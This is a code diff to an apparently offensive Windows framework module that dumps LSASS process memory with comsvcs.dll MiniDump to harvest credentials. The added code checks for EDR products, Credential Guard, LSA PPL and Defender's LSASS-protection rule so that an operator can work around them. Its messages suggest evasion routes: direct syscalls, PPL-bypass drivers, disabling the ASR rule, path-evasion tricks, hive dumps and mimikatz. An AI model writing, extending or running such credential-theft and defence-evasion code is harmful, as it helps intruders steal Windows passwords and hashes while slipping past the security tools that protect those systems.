@@ -61,6 +61,12 @@ from winxploit.core.module_result import (
     CredentialInfo,
     ModuleResult,
 )
+from winxploit.utils.defense_check import (
+    check_credential_guard,
+    check_edr_presence,
+    check_asr_rules,
+)
+from winxploit.utils.locale import parse_whoami_priv, get_reg_dword
 
 # ---------------------------------------------------------------------------
 # Constants
@@ -194,6 +200,91 @@ class ComsvcsDumpModule(BaseModule):
         )
 
     # ======================================================================
+    # Pre-flight defense checks
+    # ======================================================================
+
+    async def pre_flight_checks(self, session: Any) -> list[str]:
+        """Comprehensive pre-flight defense posture checks.
+
+        Checks for:
+        - EDR products (CrowdStrike, SentinelOne, etc.) that detect MiniDump
+        - Credential Guard (renders LSASS dump useless for plaintext creds)
+        - LSA PPL / RunAsPPL (blocks non-PPL processes from opening LSASS)
+        - ASR rule 9e6c4e1f-... (LSASS credential theft block)
+        """
+        warnings: list[str] = []
+
+        # Check for EDR products that may detect MiniDump on LSASS
+        try:
+            edr_products = await check_edr_presence(session)
+            if edr_products:
+                warnings.append(
+                    f"EDR/AV DETECTED: {', '.join(edr_products)}. "
+                    "These products commonly hook MiniDumpWriteDump and "
+                    "may block or alert on LSASS memory access. Consider "
+                    "alternative techniques (nanodump, direct syscalls) "
+                    "if comsvcs.dll method fails."
+                )
+        except Exception:
+            warnings.append("Could not query EDR/AV product presence.")
+
+        # Check for Credential Guard
+        try:
+            cred_guard, lsa_ppl = await check_credential_guard(session)
+
+            if cred_guard:
+                warnings.append(
+                    "CREDENTIAL GUARD ACTIVE: LSASS memory dump will NOT "
+                    "contain plaintext passwords or NTLM hashes for "
+                    "interactive logons. Kerberos tickets and DPAPI keys "
+                    "may still be present. Consider targeting cached "
+                    "credentials via other methods."
+                )
+
+            if lsa_ppl:
+                warnings.append(
+                    "LSA PPL (RunAsPPL) ACTIVE: LSASS is running as a "
+                    "Protected Process Light. Non-PPL processes (including "
+                    "rundll32.exe + comsvcs.dll) CANNOT open LSASS with "
+                    "the required access rights. This technique will FAIL. "
+                    "Alternatives: use a signed PPL-bypass driver, or "
+                    "extract credentials via SAM/SECURITY hive dumps instead."
+                )
+        except Exception:
+            warnings.append(
+                "Could not determine Credential Guard / LSA PPL status."
+            )
+
+        # Check ASR rule for LSASS protection
+        try:
+            asr_info = await self._check_defender_asr(session)
+            if asr_info.get("lsass_rule_enabled"):
+                warnings.append(
+                    "DEFENDER ASR RULE ACTIVE (BLOCK MODE): The ASR rule "
+                    "'Block credential stealing from lsass.exe' "
+                    "(9e6c4e1f-7d60-472f-ba1a-a39ef669e4b2) is in BLOCK "
+                    "mode. The comsvcs.dll MiniDump call will be BLOCKED. "
+                    "Consider disabling the rule (requires admin) or using "
+                    "alternative dump methods."
+                )
+            elif asr_info.get("lsass_rule_audit"):
+                warnings.append(
+                    "DEFENDER ASR RULE (AUDIT MODE): The LSASS protection "
+                    "ASR rule is in audit-only mode. The dump will SUCCEED "
+                    "but an alert WILL be generated in Windows Event Log."
+                )
+            elif asr_info.get("lsass_rule_warn"):
+                warnings.append(
+                    "DEFENDER ASR RULE (WARN MODE): The LSASS protection "
+                    "ASR rule is in warn mode. The user may see a warning "
+                    "notification."
+                )
+        except Exception:
+            warnings.append("Could not query Defender ASR rule status.")
+
+        return warnings
+
+    # ======================================================================
     # Lifecycle
     # ======================================================================
 
@@ -218,9 +309,13 @@ class ComsvcsDumpModule(BaseModule):
                     details="comsvcs.dll not found at expected path",
                 )
 
-            # Check privileges
+            # Check privileges (locale-aware parsing)
             priv_result = await self._exec(session, "whoami /priv")
-            has_debug = "SeDebugPrivilege" in priv_result[0]
+            privileges = parse_whoami_priv(priv_result[0])
+            has_debug = any(
+                p.name == "SeDebugPrivilege" and p.enabled
+                for p in privileges
+            )
 
             # Check admin
             admin_check = await self._exec(
@@ -271,12 +366,19 @@ class ComsvcsDumpModule(BaseModule):
 
             if asr_check.get("lsass_rule_enabled"):
                 details_parts.append(
-                    "WARNING: Defender ASR rule for LSASS protection is ENABLED"
+                    "WARNING: Defender ASR rule for LSASS protection is "
+                    "ENABLED (BLOCK mode) -- dump will be blocked"
                 )
                 return CheckResult(
                     vulnerable=True,
                     confidence=0.3,
                     details=". ".join(details_parts),
+                )
+
+            if asr_check.get("lsass_rule_audit"):
+                details_parts.append(
+                    "NOTE: Defender ASR LSASS rule is in AUDIT mode "
+                    "(will not block, but WILL generate alerts)"
                 )
 
             if not is_writable:
@@ -393,11 +495,35 @@ class ComsvcsDumpModule(BaseModule):
                 f"else (echo DUMP_MISSING)",
             )
             if "DUMP_MISSING" in verify_result[0]:
+                output_lines.append(
+                    "[-] Dump file was NOT created. The operation was "
+                    "likely blocked by security software."
+                )
+                output_lines.append("")
+                output_lines.append("[*] SUGGESTED ALTERNATIVES:")
+                output_lines.append(
+                    "    1. credential/lsass/nanodump -- Uses direct "
+                    "syscalls to bypass API hooking"
+                )
+                output_lines.append(
+                    "    2. credential/hive/sam_dump -- Dump SAM/SECURITY "
+                    "hives instead (no LSASS access needed)"
+                )
+                output_lines.append(
+                    "    3. Try DUMP_METHOD=cmd_copy to evade path-based "
+                    "detection rules"
+                )
+                output_lines.append(
+                    "    4. Use a PPL-bypass driver if RunAsPPL is active"
+                )
+                output_lines.append(
+                    "    5. credential/lsass/mimikatz with sekurlsa::logonpasswords"
+                )
                 return ModuleResult.failure(
                     error=(
                         f"Dump file not created at {dump_path}. "
-                        f"The operation may have been blocked by "
-                        f"security software."
+                        f"The operation was blocked by security software. "
+                        f"See output for alternative approaches."
                     ),
                     output="\n".join(output_lines),
                 )
@@ -831,27 +957,64 @@ class ComsvcsDumpModule(BaseModule):
     # ======================================================================
 
     async def _check_defender_asr(
-        self, session: Any
-    ) -> dict[str, bool]:
+        self, session: Any,
+    ) -> dict[str, Any]:
         """Check Windows Defender Attack Surface Reduction rules.
 
         Specifically checks for the LSASS credential theft prevention
         rule (GUID: 9e6c4e1f-7d60-472f-ba1a-a39ef669e4b2).
+
+        Distinguishes between enforcement modes by querying the registry:
+        - Value 1 = Block mode (will prevent the dump)
+        - Value 2 = Audit mode (logs but does NOT block)
+        - Value 6 = Warn mode (warns user but may allow)
+        - Value 0 = Disabled
+
+        Returns:
+            Dict with keys:
+            - lsass_rule_enabled: True if the rule is in Block mode
+            - lsass_rule_audit: True if the rule is in Audit mode only
+            - lsass_rule_warn: True if the rule is in Warn mode
+            - lsass_rule_mode: int mode value (0/1/2/6) or -1 if unknown
         """
-        info: dict[str, bool] = {"lsass_rule_enabled": False}
+        _LSASS_ASR_GUID = "9e6c4e1f-7d60-472f-ba1a-a39ef669e4b2"
+        info: dict[str, Any] = {
+            "lsass_rule_enabled": False,
+            "lsass_rule_audit": False,
+            "lsass_rule_warn": False,
+            "lsass_rule_mode": -1,
+        }
 
         try:
+            # Query the specific ASR rule enforcement mode from registry
             stdout, _, rc = await self._exec(
                 session,
-                "powershell.exe -NoProfile -Command \""
-                "Get-MpPreference | Select-Object "
-                "-ExpandProperty AttackSurfaceReductionRules_Ids\"",
+                'reg query "HKLM\\SOFTWARE\\Microsoft\\Windows Defender\\'
+                'Windows Defender Exploit Guard\\ASR\\Rules" '
+                f'/v {_LSASS_ASR_GUID} 2>nul',
             )
             if rc == 0 and stdout:
-                # LSASS credential stealing rule GUID
-                lsass_rule_guid = "9e6c4e1f-7d60-472f-ba1a-a39ef669e4b2"
-                if lsass_rule_guid.lower() in stdout.lower():
-                    info["lsass_rule_enabled"] = True
+                mode = get_reg_dword(stdout, _LSASS_ASR_GUID)
+                if mode is not None:
+                    info["lsass_rule_mode"] = mode
+                    if mode == 1:
+                        info["lsass_rule_enabled"] = True  # Block
+                    elif mode == 2:
+                        info["lsass_rule_audit"] = True  # Audit only
+                    elif mode == 6:
+                        info["lsass_rule_warn"] = True  # Warn
+                    # mode 0 = disabled, no flags set
+                    return info
+
+            # Fallback: use the defense_check utility for broader ASR query
+            enforcing, audit = await check_asr_rules(session)
+            if _LSASS_ASR_GUID in enforcing:
+                info["lsass_rule_enabled"] = True
+                info["lsass_rule_mode"] = 1
+            elif _LSASS_ASR_GUID in audit:
+                info["lsass_rule_audit"] = True
+                info["lsass_rule_mode"] = 2
+
         except Exception:
             pass
 
